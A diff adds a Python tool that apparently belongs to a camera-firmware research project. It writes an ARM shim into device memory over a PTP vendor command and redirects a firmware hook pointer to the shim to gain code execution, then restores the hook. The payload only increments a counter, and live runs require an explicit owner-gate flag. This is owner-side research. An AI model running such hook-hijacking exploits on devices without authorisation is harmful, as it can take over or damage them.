@@ -1,0 +1,379 @@
+#!/usr/bin/env python3
+"""sidc-payload.py — T-236 Phase B payload-round tool (OWNER-GATED; dry-run default).
+
+This tool is the A8 deliverable of T-236: it writes a host-supplied A32 shim into
+the F79 window through the validated 0x1027 Write arm, verifies it by read-back,
+installs firmware-resident cache-maintenance gadgets through the +0x890 FreeNode
+hook, installs the shim itself, and restores the installed hook.  Every stage is
+printed by --plan; --run is refused unless BOTH --run and --i-understand-this-is-
+owner-gated are supplied, and Phase B is NOT authorised by the static task.
+
+Hard boundaries (the tool enforces them):
+  * op 0x1027 only for window access (Send = read, Write = write);
+  * op 0x1002 / 0x1014 for the PTP session only;
+  * NO 0x1025 and NO 0x1021..0x1026 anywhere (no trigger op, no COLDDATA save);
+  * window writes only at offsets >= 0x400 (nothing in the COLDDATA record);
+  * the original +0x890 family is always restored and verified after every hook
+    write, before the card may be reseated;
+  * never use 0x4000114C (it clears SCTLR cache-enable bits).
+
+Evidence and design (all static, at repo HEAD ec7d701):
+  research/disassembly/T-236-payload-round.md
+  research/disassembly/T-234-freenode-hook-target.md
+  research/disassembly/T-216-0x1027-window-map.md
+  research/disassembly/T-221-payload-acceptance.md
+  research/hardware/t226-ddi0406c-tre-semantics.md
+
+Usage (dry-run; no USB access):
+  python3 -I tools/h12/sidc-payload.py --plan
+  python3 -I tools/h12/sidc-payload.py --check-image
+
+Owner-gated live use (NOT part of T-236):
+  python3 -I tools/h12/sidc-payload.py --run --i-understand-this-is-owner-gated
+  python3 -I tools/h12/sidc-payload.py --restore --i-understand-this-is-owner-gated
+"""
+from __future__ import annotations
+
+import argparse
+import hashlib
+import importlib.util
+import os
+import struct
+import sys
+import time
+
+# --- validated constants (T-214/T-215/T-216/T-221/T-234/T-236) --------------
+
+VID, PID = 0x04CB, 0x030A
+REC_BASE = 0x40E4DF02           # F79 write window base
+OP_RDWR = 0x1027                # P1 = (mode<<16)|offset ; mode 0 = Send, 1 = Write
+OP_OPEN = 0x1002
+OP_CLOSE = 0x1014
+WINDOW_OFF_MAX = 0xFFFF
+RECORD_HI = 0x400               # COLDDATA record: never write below this offset
+
+HOOK_OFF = 0x122A               # 16-byte block; dword 1 = [VFS+0x890]
+FAMILY = [0x4005B8E4, 0x4005B90C, 0x4005B72C, 0x40E62C58]  # installed block
+
+#: Placement chosen by T-236: window offset 0x9FE, VA 0x40E4E900.
+#: 0x40E4E900 mod 4 == 0 (A32 entry); 0x9FE mod 4 == 2; the whole 32-byte
+#: image and the counter live in the 64-byte D line [0x900,0x940).
+PLACE_OFF = 0x9FE
+PLACE_VA = REC_BASE + PLACE_OFF          # 0x40E4E900
+COUNTER_VA = PLACE_VA + 0x1C             # 0x40E4E91C
+COUNTER_SEED = 0x5A5A0000
+TAIL_TARGET = 0x4005B90C                 # the installed FreeNode hook (returns 1)
+
+#: The five A32 instructions and the three literal words (T-236 A6).
+PAYLOAD_WORDS = [
+    0xE59F200C,   # ldr r2, [pc, #12]   ; r2 = &COUNTER (literal at +0x14)
+    0xE5923000,   # ldr r3, [r2]
+    0xE2833001,   # add r3, r3, #1
+    0xE5823000,   # str r3, [r2]
+    0xE59FF000,   # ldr pc, [pc, #0]    ; tail-branch to TAIL_TARGET (literal at +0x18)
+    COUNTER_VA,   # +0x14 literal: address of COUNTER
+    TAIL_TARGET,  # +0x18 literal: 0x4005B90C (bit 0 = 0 -> A32)
+    COUNTER_SEED, # +0x1C COUNTER
+]
+PAYLOAD = b"".join(struct.pack("<I", w) for w in PAYLOAD_WORDS)
+PAYLOAD_SHA256 = "8cb2372700b74ff8806fa133e9605d4bce38b5b04ade1273e73362db12697dd7"
+
+#: The two flash-resident gadgets the report grades (A2/A4).  The merged
+#: 0x40002740 variant is documented but not the default (see A8 in the report).
+GADGET_D = 0x40002618   # DCCISW (clean+invalidate L1 D by set/way), returns 0x2000
+GADGET_I = 0x40002720   # ICIALLU + DSB + ISB, leaves r0 = rec (>= 0)
+
+def hook_block(target: int) -> list[int]:
+    """The 16-byte +0x890 block with a chosen dword 1, neighbours preserved."""
+    return [FAMILY[0], target, FAMILY[2], FAMILY[3]]
+
+def log(msg: str) -> None:
+    print(f"[{time.strftime('%H:%M:%S')}] {msg}")
+
+def _emit(kind: str, op: int = 0, params: list[int] | None = None, comment: str = "") -> None:
+    """One machine-readable plan/command line plus an optional comment."""
+    if kind == "CMD":
+        line = f"CMD op=0x{op:04X}"
+        for i, p in enumerate(params or [], start=1):
+            line += f" p{i}=0x{p:08X}"
+    else:
+        line = f"# {kind}"
+    if comment:
+        line += f"  ; {comment}"
+    print(line)
+
+def _check_image() -> int:
+    if len(PAYLOAD) != 32:
+        print(f"FAIL: payload length {len(PAYLOAD)} != 32")
+        return 1
+    sha = hashlib.sha256(PAYLOAD).hexdigest()
+    print(f"payload words: {' '.join(f'{w:08X}' for w in PAYLOAD_WORDS)}")
+    print(f"payload bytes: {PAYLOAD.hex()}")
+    print(f"payload sha256: {sha}")
+    if sha != PAYLOAD_SHA256:
+        print(f"FAIL: SHA-256 differs from the recorded {PAYLOAD_SHA256}")
+        return 1
+    if PLACE_VA % 4 != 0:
+        print(f"FAIL: entry {PLACE_VA:#x} is not A32-aligned")
+        return 1
+    if TAIL_TARGET & 1:
+        print("FAIL: tail target has bit 0 set (Thumb)")
+        return 1
+    if PLACE_VA + 8 + 12 != PLACE_VA + 0x14:
+        print("FAIL: lit_ctr offset")
+        return 1
+    if PLACE_VA + 0x10 + 8 + 0 != PLACE_VA + 0x18:
+        print("FAIL: lit_orig offset")
+        return 1
+    print("image checks PASS")
+    return 0
+
+def plan() -> int:
+    """Print every command of the two-pop payload round; send nothing."""
+    print("# T-236 payload round — DRY RUN. No USB access. No device writes.")
+    print(f"# slice REC={REC_BASE:#010x}; window write offsets 0x0000..0xFFFF; "
+          f"placement off={PLACE_OFF:#06x} VA={PLACE_VA:#010x}")
+    print(f"# payload sha256 {PAYLOAD_SHA256}")
+    print()
+    _emit("STEP", comment="0 baseline reads (stability double-read)")
+    _emit("CMD", OP_OPEN, [1], "OpenSession(1)")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "baseline: hook block [+0x122A]")
+    _emit("CMD", OP_RDWR, [0x121A], "baseline: free head / in-use head [+0x121A]")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "baseline placement read #1 (stability)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "baseline placement read #2 (stability)")
+    _emit("CMD", OP_RDWR, [0x3F0], "baseline: COLDDATA tail sum block [+0x3F0]")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "baseline placement read #1 again (separated)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "baseline placement read #2 again (separated)")
+    print()
+    _emit("STEP", comment="1 write + verify the 32-byte A32 shim")
+    b0 = PAYLOAD_WORDS[0:4]
+    b1 = PAYLOAD_WORDS[4:8]
+    _emit("CMD", OP_RDWR, [0x10000 | PLACE_OFF] + b0,
+          f"WRITE payload block A -> {PLACE_VA:#010x} (16 B)")
+    _emit("CMD", OP_RDWR, [0x10000 | (PLACE_OFF + 0x10)] + b1,
+          f"WRITE payload block B -> {PLACE_VA + 0x10:#010x} (16 B)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "verify block A (expect the A6 words)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "verify block B / COUNTER seed 0x5A5A0000")
+    print()
+    _emit("STEP", comment="2 D-clean gadget")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + hook_block(GADGET_D),
+          f"install D gadget {GADGET_D:#010x} in [+0x890]")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify hook = D gadget")
+    _emit("PAUSE", comment="OWNER: remove the card (card-OUT unmount) and wait for it to settle")
+    _emit("CMD", OP_RDWR, [0x121A], "post-D heads (the free must have happened)")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "post-D hook block")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "post-D placement block A")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "post-D placement block B / counter untouched")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + FAMILY, "RESTORE the installed hook family")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify restore = 0x4005B90C")
+    _emit("PAUSE", comment="OWNER: reinsert the card (card-IN mount) and wait")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "post-mount placement block A (must be unchanged)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "post-mount placement block B / counter seed")
+    print()
+    _emit("STEP", comment="3 I-invalidate gadget")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + hook_block(GADGET_I),
+          f"install I gadget {GADGET_I:#010x} in [+0x890]")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify hook = I gadget")
+    _emit("PAUSE", comment="OWNER: remove the card (card-OUT unmount) and wait")
+    _emit("CMD", OP_RDWR, [0x121A], "post-I heads")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "post-I hook block")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "post-I placement block A")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "post-I placement block B / counter seed")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + FAMILY, "RESTORE the installed hook family")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify restore = 0x4005B90C")
+    _emit("PAUSE", comment="OWNER: reinsert the card and wait")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "post-mount placement block A (must be unchanged)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "post-mount placement block B / counter seed")
+    print()
+    _emit("STEP", comment="4 execute the host payload")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + hook_block(PLACE_VA),
+          f"install the host payload {PLACE_VA:#010x} in [+0x890]")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify hook = host payload")
+    _emit("CMD", OP_RDWR, [PLACE_OFF], "freshness: placement block A")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x10], "freshness: placement block B / counter seed")
+    _emit("PAUSE", comment="OWNER: remove the card (the payload should run)")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x1C], "COUNTER read (+0xA1A; expect 0x5A5A0000 + n)")
+    _emit("CMD", OP_RDWR, [0x121A], "post-payload heads (n from the walk pair)")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "post-payload hook block")
+    _emit("CMD", OP_RDWR, [0x3F0], "post-payload COLDDATA tail sum block")
+    _emit("CMD", OP_RDWR, [0x10000 | HOOK_OFF] + FAMILY,
+          "RESTORE the installed hook family BEFORE the reseat")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "verify restore = 0x4005B90C")
+    _emit("PAUSE", comment="OWNER: reinsert the card")
+    _emit("CMD", OP_RDWR, [PLACE_OFF + 0x1C], "final COUNTER read")
+    _emit("CMD", OP_RDWR, [HOOK_OFF], "final hook block")
+    _emit("CMD", OP_CLOSE, [], "CloseSession")
+    print("# dry run complete — nothing was sent")
+    return 0
+
+def _load_writer():
+    """Import the validated PtpUsb framing from sidc-write.py (same directory)."""
+    path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "sidc-write.py")
+    spec = importlib.util.spec_from_file_location("sidc_write_mod", path)
+    if spec is None or spec.loader is None:
+        raise RuntimeError(f"cannot load {path}")
+    mod = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(mod)
+    return mod
+
+def _pause(text: str) -> None:
+    log(text)
+    try:
+        input("press Enter when done ... ")
+    except EOFError:
+        pass
+
+def run_round(p) -> int:
+    """Owner-gated live round.  Every failure path restores the hook."""
+    state: dict[str, object] = {"hook_dirty": False}
+
+    def restore(p) -> bool:
+        code, _ = p.write16(HOOK_OFF, FAMILY)
+        code2, params = p.read16(HOOK_OFF)
+        ok = code == 0x2001 and code2 == 0x2001 and list(params[1:5]) == FAMILY
+        state["hook_dirty"] = not ok
+        return ok
+
+    def install(p, target: int, label: str) -> bool:
+        code, _ = p.write16(HOOK_OFF, hook_block(target))
+        code2, params = p.read16(HOOK_OFF)
+        ok = code == 0x2001 and code2 == 0x2001 and list(params[1:5]) == hook_block(target)
+        state["hook_dirty"] = not ok
+        log(f"{label}: {'installed' if ok else 'FAILED'}")
+        return ok
+
+    def read_heads(p):
+        code, params = p.read16(0x121A)
+        if code != 0x2001 or len(params) != 5:
+            return None
+        return params[1], params[2]
+
+    def read_payload(p):
+        c1, p1 = p.read16(PLACE_OFF)
+        c2, p2 = p.read16(PLACE_OFF + 0x10)
+        if c1 != 0x2001 or c2 != 0x2001 or len(p1) != 5 or len(p2) != 5:
+            return None
+        return list(p1[1:5]) + list(p2[1:5])
+
+    def payload_ok(p, label: str) -> bool:
+        got = read_payload(p)
+        if got != PAYLOAD_WORDS:
+            log(f"ABORT: {label}: the payload bytes are not the A6 image")
+            return False
+        return True
+
+    try:
+        p.open_session()
+        code, params = p.read16(HOOK_OFF)
+        if code != 0x2001 or list(params[1:5]) != FAMILY:
+            log("ABORT: the baseline hook block is not the installed family")
+            return 10
+        # A1 stability double-read, separated by the head read.
+        first = read_payload(p)
+        heads0 = read_heads(p)
+        second = read_payload(p)
+        if first is None or second is None or first != second:
+            log(f"ABORT: the placement is not stable (first={first}, second={second})")
+            return 11
+        log(f"placement stable: {' '.join(f'{w:08X}' for w in first)}")
+        # write + verify the payload
+        code, _ = p.write16(PLACE_OFF, PAYLOAD_WORDS[0:4])
+        code2, _ = p.write16(PLACE_OFF + 0x10, PAYLOAD_WORDS[4:8])
+        if code != 0x2001 or code2 != 0x2001 or not payload_ok(p, "write verify"):
+            log("ABORT: payload write/verify failed")
+            return 12
+        log("payload written and verified")
+
+        for idx, (target, label) in enumerate([(GADGET_D, "D gadget"), (GADGET_I, "I gadget")]):
+            if not install(p, target, label):
+                return 20 + idx
+            _pause("OWNER: remove the card now (card-OUT); wait for the event to settle")
+            log(f"{label} post heads: {read_heads(p)}")
+            if not payload_ok(p, f"{label} post-pop"):
+                restore(p)
+                return 40 + idx
+            if not restore(p):
+                log("ABORT: restore after the gadget failed")
+                return 30 + idx
+            _pause("OWNER: reinsert the card; wait for the mount to settle")
+            if not payload_ok(p, f"{label} post-mount"):
+                return 41 + idx
+
+        if not payload_ok(p, "pre-payload"):
+            return 50
+        if not install(p, PLACE_VA, "payload"):
+            return 51
+        _pause("OWNER: remove the card now (the payload should run)")
+        code, params = p.read16(PLACE_OFF + 0x1C)
+        counter = params[1] if code == 0x2001 and len(params) == 5 else None
+        log(f"COUNTER: {counter if counter is None else hex(counter)} (seed {COUNTER_SEED:#x})")
+        log(f"post-payload heads: {read_heads(p)}")
+        if not restore(p):
+            log("ABORT: final restore failed — do NOT reseat until the hook is verified")
+            return 60
+        _pause("OWNER: reinsert the card")
+        code, params = p.read16(PLACE_OFF + 0x1C)
+        log(f"final counter: {params[1] if code == 0x2001 and len(params) == 5 else 'read failed'}")
+        return 0
+    finally:
+        if state.get("hook_dirty"):
+            try:
+                if restore(p):
+                    log("cleanup: the installed hook family was restored and verified")
+                else:
+                    log("WARNING: cleanup restore did not verify — power-cycle before any further use")
+            except Exception as exc:
+                log(f"WARNING: cleanup restore failed ({exc}) — power-cycle before any further use")
+        try:
+            p.close_session()
+        except Exception:
+            pass
+        p.close()
+
+def run_live(restore_only: bool) -> int:
+    mod = _load_writer()
+    p = mod.PtpUsb()
+    if restore_only:
+        try:
+            p.open_session()
+            code, _ = p.write16(HOOK_OFF, FAMILY)
+            code2, params = p.read16(HOOK_OFF)
+            ok = code == 0x2001 and code2 == 0x2001 and list(params[1:5]) == FAMILY
+            log(f"restore: {'PASS' if ok else 'CHECK MANUALLY'}")
+            return 0 if ok else 1
+        finally:
+            try:
+                p.close_session()
+            except Exception:
+                pass
+            p.close()
+    return run_round(p)
+
+def main() -> int:
+    ap = argparse.ArgumentParser(description="T-236 payload round (owner-gated; dry-run default)")
+    ap.add_argument("--plan", action="store_true", help="print every command; send nothing")
+    ap.add_argument("--check-image", action="store_true", help="verify the payload bytes/SHA/literals")
+    ap.add_argument("--run", action="store_true", help="execute the live round (requires the gate flag)")
+    ap.add_argument("--restore", action="store_true", help="write the installed hook family back")
+    ap.add_argument("--i-understand-this-is-owner-gated", action="store_true",
+                    help="required with --run/--restore: Phase B needs explicit owner approval")
+    args = ap.parse_args()
+
+    if args.plan or args.check_image:
+        rc = 0
+        if args.check_image:
+            rc |= _check_image()
+        if args.plan:
+            rc |= plan()
+        return rc
+    if args.run or args.restore:
+        if not args.i_understand_this_is_owner_gated:
+            print("REFUSING: --run/--restore requires --i-understand-this-is-owner-gated")
+            print("T-236 is static; Phase B needs an explicit owner go recorded on XHF-409.")
+            return 2
+        return run_live(args.restore and not args.run)
+    ap.print_help()
+    return 2
+
+if __name__ == "__main__":
+    sys.exit(main())
